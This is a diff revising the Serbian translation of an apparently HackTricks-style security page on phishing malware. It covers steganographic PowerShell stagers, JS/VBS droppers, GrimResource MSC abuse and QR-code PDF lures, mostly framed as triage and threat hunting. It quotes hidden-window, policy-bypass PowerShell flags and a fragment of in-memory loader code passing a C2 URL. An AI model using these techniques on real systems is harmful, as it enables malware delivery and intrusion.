+- Pouzdane binarne datoteke učitavaju datoteke **`.cpl` / `.dll`** iz istog direktorijuma koji nije sistemski.
+- Tekstualni blobovi u Base64 formatu zapisani u direktorijum **`C:\Windows\Tasks\`** , koje zatim čita modul učitan bočnim putem.
 
-## Payloadi omeđeni steganografskim markerima u slikama (PowerShell stager)
+## <span class="translation-source-anchor" id="steganography-delimited-payloads-in-images-powershell-stager"></span>Payloadi omeđeni steganografskim oznakama u slikama (PowerShell pokretač)
 
-Noviji lanci loadera isporučuju zamaskirani JavaScript/VBS koji dekodira i pokreće Base64 PowerShell stager. Taj stager preuzima sliku (često GIF) koja sadrži .NET DLL kodiran u Base64 i sakriven kao običan tekst između jedinstvenih početnih i završnih markera. Skripta traži te graničnike (primeri zabeleženi u divljini: «<<sudo_png>> … <<sudo_odt>>>»), izdvaja tekst između njih, dekodira ga iz Base64 u bajtove, učitava assembly u memoriju i poziva poznatu ulaznu metodu prosleđujući joj C2 URL.<sup>[[5]](#references)</sup>
+Nedavni lanci učitavanja isporučuju zamaskirani JavaScript/VBS koji dekodira i pokreće PowerShell pokretač u Base64 formatu. Taj pokretač preuzima sliku (često GIF) koja sadrži .NET DLL kodiran u Base64 formatu i skriven kao običan tekst između jedinstvenih početnih i završnih oznaka. Skripta traži ove razdelnike (primeri zabeleženi u praksi: «<<sudo_png>> … <<sudo_odt>>>»), izdvaja tekst između njih, dekodira ga iz Base64 u bajtove, učitava sklop u memoriju i poziva poznatu ulaznu metodu sa C2 URL-om.<sup>[[5]](#references)</sup>
 
 Tok rada
-- Faza 1: JS/VBS dropper u arhivi → dekodira ugrađeni Base64 → pokreće PowerShell stager sa -nop -w hidden -ep bypass.
-- Faza 2: PowerShell stager → preuzima sliku, izdvaja Base64 omeđen markerima, učitava .NET DLL u memoriju i poziva njegovu metodu (npr. VAI), prosleđujući joj C2 URL i opcije.
-- Faza 3: Loader preuzima završni payload i obično ga ubacuje pomoću process hollowing-a u pouzdani binarni fajl (najčešće MSBuild.exe).<sup>[[7]](#references)[[8]](#references)</sup> Više o process hollowing-u i proxy izvršavanju preko pouzdanih uslužnih programa pogledajte ovde:
+- Faza 1: Arhivirani JS/VBS dropper → dekodira ugrađeni Base64 → pokreće PowerShell pripremnu fazu sa -nop -w hidden -ep bypass.
+- Faza 2: PowerShell pripremna faza → preuzima sliku, izdvaja Base64 omeđen markerima, učitava .NET DLL u memoriju i poziva njegovu metodu (npr. VAI), prosleđujući C2 URL i opcije.
+- Faza 3: Učitavač preuzima završni sadržaj i obično ga ubacuje tehnikom procesnog izdubljivanja u pouzdani binarni fajl (najčešće MSBuild.exe).<sup>[[7]](#references)[[8]](#references)</sup> Više o procesnom izdubljivanju i izvršavanju preko pouzdanih pomoćnih programa pročitajte ovde:
 
 {{#ref}}
 ../../reversing/common-api-used-in-malware.md
 {{#endref}}
 
-PowerShell primer za izdvajanje DLL-a iz slike i pozivanje .NET metode u memoriji:
+Primer PowerShell komande za izdvajanje DLL-a iz slike i pozivanje .NET metode u memoriji:
 
 <details>
-<summary>PowerShell ekstraktor stego payloada i loader</summary>
+<summary>PowerShell alat za izdvajanje steganografskog sadržaja i učitavanje</summary>
 
 ```powershell
 # Download the carrier image and extract a Base64 DLL between custom markers, then load and invoke it in-memory
@@ -352,35 +352,35 @@ $null = $method.Invoke($null, @($C2, $env:PROCESSOR_ARCHITECTURE))
 </details>
 
 Napomene
-- Ovo je ATT&CK T1027.003 (steganografija/sakrivanje markera).<sup>[[6]](#references)</sup> Markeri se razlikuju od kampanje do kampanje.
-- AMSI/ETW bypass i deobfuskacija stringova obično se primenjuju pre učitavanja assembly-ja.
-- Lov na pretnje: skenirajte preuzete slike u potrazi za poznatim graničnicima; identifikujte PowerShell koji pristupa slikama i odmah dekodira Base64 blobove.
+- Ovo je ATT&CK T1027.003 (steganografija/sakrivanje markera).<sup>[[6]](#references)</sup> Markeri se razlikuju među kampanjama.
+- Zaobilaženje AMSI/ETW-a i deobfuskacija nizova često se primenjuju pre učitavanja sklopa.
+- Potraga: skenirajte preuzete slike u potrazi za poznatim razdelnicima; identifikujte PowerShell procese koji pristupaju slikama i odmah dekodiraju Base64 blokove.
 
-Pogledajte i stego alate i tehnike izdvajanja podataka:
+Pogledajte i alate za steganografiju i tehnike izdvajanja:
 
 {{#ref}}
 ../../stego/workflow/README.md#quick-triage-checklist-first-10-minutes
 {{#endref}}
 
-## JS/VBS dropperi → Base64 PowerShell staging
+## <span class="translation-source-anchor" id="jsvbs-droppers--base64-powershell-staging"></span>JS/VBS dropperi → PowerShell priprema putem Base64 kodiranja
 
-Čest početni korak je mali, snažno obfuskiran `.js` ili `.vbs` fajl isporučen u arhivi. Njegova jedina svrha je da dekodira ugrađeni Base64 string i pokrene PowerShell sa `-nop -w hidden -ep bypass` radi pokretanja sledeće faze preko HTTPS-a.<sup>[[5]](#references)</sup>
+Česta početna faza je mala, snažno zamaskirana datoteka `.js` ili `.vbs` isporučena unutar arhive. Njena jedina svrha je da dekodira ugrađeni Base64 niz i pokrene PowerShell sa `-nop -w hidden -ep bypass` radi pokretanja sledeće faze preko HTTPS-a.<sup>[[5]](#references)</sup>
 
 Osnovna logika (apstraktno):
-- Pročitaj sadržaj sopstvenog fajla
-- Pronađi Base64 blob između besmislenih stringova
+- Pročitaj sadržaj sopstvene datoteke
+- Pronađi Base64 blok između nasumičnih nizova
 - Dekodiraj u ASCII PowerShell
-- Izvrši pomoću `wscript.exe`/`cscript.exe`, koji pokreće `powershell.exe`
+- Pokreni pomoću `wscript.exe`/`cscript.exe`, uz pozivanje `powershell.exe`
 
-Indikatori za lov na pretnje
-- Arhivirani JS/VBS prilozi koji pokreću `powershell.exe` sa `-enc`/`FromBase64String` u komandnoj liniji.
-- `wscript.exe` koji pokreće `powershell.exe -nop -w hidden` iz privremenih putanja korisnika.
+Indikatori za potragu
+- Arhivirani JS/VBS prilozi koji pokreću `powershell.exe`, uz `-enc`/`FromBase64String` u komandnoj liniji.
+- `wscript.exe` pokreće `powershell.exe -nop -w hidden` iz privremenih putanja korisnika.
 
-## MSC dokumenti kao kontejneri za izvršavanje (GrimResource)
+## <span class="translation-source-anchor" id="msc-documents-as-execution-containers-grimresource"></span>MSC dokumenti kao izvršni kontejneri (GrimResource)
 
-Microsoft Management Console fajlovi (`.msc`) su XML definicije konzole koje se obično otvaraju pomoću `mmc.exe`. **GrimResource** zloupotrebljava referencu `StringTable` ka resursu `apds.dll` koji sadrži staru XSS ranjivost, pa otvaranje posebno napravljenе konzole od strane korisnika pokreće JavaScript unutar `mmc.exe`. U posmatranim uzorcima kombinovana je obfuskacija zasnovana na `transformNode` sa **DotNetToJScript** radi instanciranja .NET payload-a, bez uobičajenog puta preko Office makroa.<sup>[[9]](#references)</sup>
+Datoteke Microsoft Management Console-a (`.msc`) su XML definicije konzole koje se obično otvaraju pomoću `mmc.exe`. **GrimResource** zloupotrebljava referencu `StringTable` na resurs `apds.dll` koji sadrži stari XSS propust, pa otvaranje tako pripremljene konzole pokreće JavaScript unutar `mmc.exe`. Uočeni uzorci kombinovali su obfuskaciju zasnovanu na `transformNode` sa alatom **DotNetToJScript** da bi pokrenuli .NET sadržaj bez uobičajenog puta preko Office makroa.<sup>[[9]](#references)</sup>
 
-Za statičku trijažu, tretirajte nepouzdan MSC kao tekst i **nemojte ga otvarati dvostrukim klikom**:<sup>[[9]](#references)</sup>
+Za statičku trijažu, tretirajte nepouzdani MSC kao tekst i **nemojte** ga otvarati dvostrukim klikom:<sup>[[9]](#references)</sup>
 
 ```bash
 file lure.msc
@@ -389,13 +389,13 @@ grep -Eina 'apds\.dll|res://|StringTable|transformNode|ActiveXObject|FromBase64S
 strings -el lure.msc | grep -Ei 'powershell|cmd\.exe|http|base64'
 ```
 
-Pivoti u runtime-u sa visokim signalom su slučajevi kada `mmc.exe` učitava CLR ili skriptne komponente, uspostavlja mrežne veze ili pokreće `powershell.exe`, `cmd.exe`, `wscript.exe`, `cscript.exe`, `mshta.exe`, `rundll32.exe` ili neočekivanu izvršnu datoteku. Format je legitiman, zato detekcije treba da povezuju **poreklo + sumnjiv XML/skriptni sadržaj + ponašanje `mmc.exe`**, umesto da blokiraju svaki MSC.<sup>[[9]](#references)</sup>
+Ključni pokazatelji tokom izvršavanja su da `mmc.exe` učitava CLR ili skriptne komponente, uspostavlja mrežne veze ili pokreće `powershell.exe`, `cmd.exe`, `wscript.exe`, `cscript.exe`, `mshta.exe`, `rundll32.exe` ili neočekivanu izvršnu datoteku. Format je legitiman, pa bi detekcije trebalo da povezuju **izvor + sumnjiv XML/skriptni sadržaj + ponašanje procesa `mmc.exe`** , umesto da blokiraju sve MSC datoteke.<sup>[[9]](#references)</sup>
 
-## PDF/QR preusmerivači i kontrola isporuke payload-a
+## <span class="translation-source-anchor" id="pdfqr-redirectors-and-payload-gating"></span>PDF/QR preusmerivači i uslovno isporučivanje sadržaja
 
-PDF ne mora da sadrži exploit da bi bio koristan. U novijim kampanjama, u dokumentu koji izgleda bezazleno nalazi se **QR kod ili obična veza** koja preusmerava sesiju pregledača izvan kontrola pošte i prilagođava odredište adresi primaoca. Microsoft je dokumentovao PDF-ove iz 2025. čiji su QR URL-ovi bili jedinstveni za svakog primaoca i vodili do infrastrukture za krađu akreditiva RaccoonO365; u paralelnom lancu korišćena je provera IP-a/okruženja kako bi se odabranim posetiocima prikazala putanja JavaScript/MSI, a skenerima ili klijentima kojima pristup nije dozvoljen bezazlen PDF.<sup>[[10]](#references)</sup>
+PDF-u nije potreban eksploit da bi bio koristan. U novijim kampanjama, u dokumentu bezazlenog izgleda nalazi se **QR kod ili obična veza** , sesija pregledača se izmešta izvan kontrola e-pošte, a odredište se personalizuje adresom primaoca. Microsoft je dokumentovao PDF-ove iz 2025. čiji su URL-ovi u QR kodovima bili jedinstveni za svakog primaoca i vodili do infrastrukture za krađu akreditiva RaccoonO365; paralelni lanac koristio je uslovljavanje na osnovu IP adrese/okruženja da bi odabranim posetiocima vratio putanju do JavaScript/MSI datoteke, a skenerima ili nedozvoljenim klijentima bezazleni PDF.<sup>[[10]](#references)</sup>
 
-Tokom trijaže proverite i PDF radnje i renderovane QR kodove. QR kod može biti nacrtan vektorski, a ne sačuvan kao slika koja se može izdvojiti, zato rasterizujte svaku stranicu, pored izdvajanja ugrađenih slika:
+Proverite i radnje u PDF-u i prikazane QR kodove. QR kod može biti nacrtan kao vektorska grafika, a ne sačuvan kao slika koja se može izdvojiti, zato rasterizujte svaku stranicu i izdvojte ugrađene slike:
 
 ```bash
 pdfid.py lure.pdf
@@ -407,11 +407,11 @@ pdftoppm -png -r 300 lure.pdf page
 zbarimg --quiet image-*.png page-*.png
 ```
 
-Pregledajte dekodirana odredišta i preusmeravanja iz izolovanog sistema za analizu, bez autentifikacije. Korisni indikatori za potragu uključuju PDF-ove koji sadrže samo QR kod uz gotovo prazna tela poruka, adresu e-pošte primaoca ugrađenu u parametar upita, nekoliko preusmeravanja preko pouzdanih hosting servisa i različit sadržaj u zavisnosti od IP adrese, geolokacije, kolačića, referrera ili user-agenta. Uporedite zahteve pomoću kontrolisanih profila jer jedno preuzimanje iz sandbox-a može dobiti samo mamac.<sup>[[10]](#references)</sup>
+Proverite dekodirana odredišta i preusmeravanja iz izolovanog sistema za analizu, bez prijavljivanja. Korisni pokazatelji za lov na pretnje uključuju PDF-ove koji sadrže samo QR kod uz gotovo prazno telo poruke, imejl primaoca ugrađen u parametar upita, nekoliko preusmeravanja preko pouzdanih usluga hostinga i različit sadržaj koji se vraća u zavisnosti od IP adrese, geolokacije, kolačića, zaglavlja referera ili korisničkog agenta. Uporedite zahteve pomoću kontrolisanih profila jer jedno preuzimanje u sandbox okruženju može dobiti samo mamac.<sup>[[10]](#references)</sup>
 
-## Windows datoteke za krađu NTLM hash-eva
+## <span class="translation-source-anchor" id="windows-files-to-steal-ntlm-hashes"></span>Windows datoteke za krađu NTLM heševa
 
-Proverite stranicu o **mestima za krađu NTLM kredencijala**:
+Pogledajte stranicu o **mestima za krađu NTLM akreditiva**:
 
 {{#ref}}
 ../../windows-hardening/ntlm/places-to-steal-ntlm-creds.md
@@ -420,22 +420,22 @@ Proverite stranicu o **mestima za krađu NTLM kredencijala**:
 
 
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [HTB Job – LibreOffice macro → IIS webshell → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
-- [2] [Check Point Research – Kampanja ZipLine: sofisticirani phishing napad usmeren na kompanije u SAD-u](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
-- [3] [Rapid7 – Zlonamerni softver à la Mode: praćenje tradecraft-a Dropping Elephant kroz lanac loader-a sa temom Kine](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
-- [4] [Otmica TypeLib-a – nova COM tehnika za postojanost (CICADA8)](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
-- [5] [Unit 42 – PhantomVAI Loader isporučuje razne infostealer-e](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
-- [6] [MITRE ATT&CK – Steganografija (T1027.003)](https://attack.mitre.org/techniques/T1027/003/)
-- [7] [MITRE ATT&CK – Process Hollowing (T1055.012)](https://attack.mitre.org/techniques/T1055/012/)
-- [8] [MITRE ATT&CK – Proxy izvršavanje pomoću pouzdanih developerskih alata: MSBuild (T1127.001)](https://attack.mitre.org/techniques/T1127/001/)
+- [1] [HTB Job – LibreOffice makro → IIS veb-školjka → GodPotato](https://0xdf.gitlab.io/2026/01/26/htb-job.html)
+- [2] [Check Point Research – kampanja ZipLine: sofisticirani fišing napad usmeren na kompanije u SAD](https://research.checkpoint.com/2025/zipline-phishing-campaign/)
+- [3] [Rapid7 – zlonamerni softver à la Mode: praćenje taktika grupe Dropping Elephant kroz lanac učitavača s temom Kine](https://www.rapid7.com/blog/post/tr-malware-tracking-dropping-elephant-tradecraft-china-themed-loader-chain)
+- [4] [Otmica TypeLib-a – nova tehnika COM postojanosti (CICADA8)](https://cicada-8.medium.com/hijack-the-typelib-new-com-persistence-technique-32ae1d284661)
+- [5] [Unit 42 – učitavač PhantomVAI isporučuje razne programe za krađu informacija](https://unit42.paloaltonetworks.com/phantomvai-loader-delivers-infostealers/)
+- [6] [MITRE ATT&CK – steganografija (T1027.003)](https://attack.mitre.org/techniques/T1027/003/)
+- [7] [MITRE ATT&CK – praznjenje procesa (T1055.012)](https://attack.mitre.org/techniques/T1055/012/)
+- [8] [MITRE ATT&CK – posredničko izvršavanje preko pouzdanih razvojnih alata: MSBuild (T1127.001)](https://attack.mitre.org/techniques/T1127/001/)
 - [9] [Elastic Security Labs – GrimResource: Microsoft Management Console za početni pristup i izbegavanje detekcije](https://www.elastic.co/security-labs/threat-command/grimresource)
-- [10] [Microsoft Security Blog – Akteri pretnji koriste poresku sezonu za pokretanje phishing kampanja s poreskom tematikom](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
-- [11] [Cisco Talos – Lanac isporuke UAT-11587 i backdoor Antino](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
-- [12] [FortiGuard Labs - BITTER proširuje svoj arsenal pomoću PapRAT-a](https://www.fortinet.com/blog/threat-research/bitter-expands-its-arsenal-with-paprat)
-- [13] [Microsoft Learn - komanda ftp](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/ftp)
-- [14] [LOLBAS - Ftp.exe](https://lolbas-project.github.io/lolbas/Binaries/Ftp/)
-- [15] [Microsoft Learn - prilagođeni tip radnje 2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
-- [16] [Microsoft Learn - opcije obrade povratnih vrednosti prilagođenih radnji](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
+- [10] [Microsoft Security Blog – akteri pretnji koriste poresku sezonu za sprovođenje fišing kampanja s poreskom tematikom](https://www.microsoft.com/en-us/security/blog/2025/04/03/threat-actors-leverage-tax-season-to-deploy-tax-themed-phishing-campaigns/)
+- [11] [Cisco Talos – lanac isporuke UAT-11587 i zadnja vrata Antino](https://blog.talosintelligence.com/china-nexus-uat-11587-targets-government-and-policy-organizations-across-asia-with-antino-backdoor/)
+- [12] [FortiGuard Labs – BITTER proširuje svoj arsenal pomoću PapRAT-a](https://www.fortinet.com/blog/threat-research/bitter-expands-its-arsenal-with-paprat)
+- [13] [Microsoft Learn – ftp komanda](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/ftp)
+- [14] [LOLBAS – Ftp.exe](https://lolbas-project.github.io/lolbas/Binaries/Ftp/)
+- [15] [Microsoft Learn – prilagođeni tip radnje 2](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-type-2)
+- [16] [Microsoft Learn – opcije obrade povratne vrednosti prilagođene radnje](https://learn.microsoft.com/en-us/windows/win32/msi/custom-action-return-processing-options)
 {{#include ../../banners/hacktricks-training.md}}
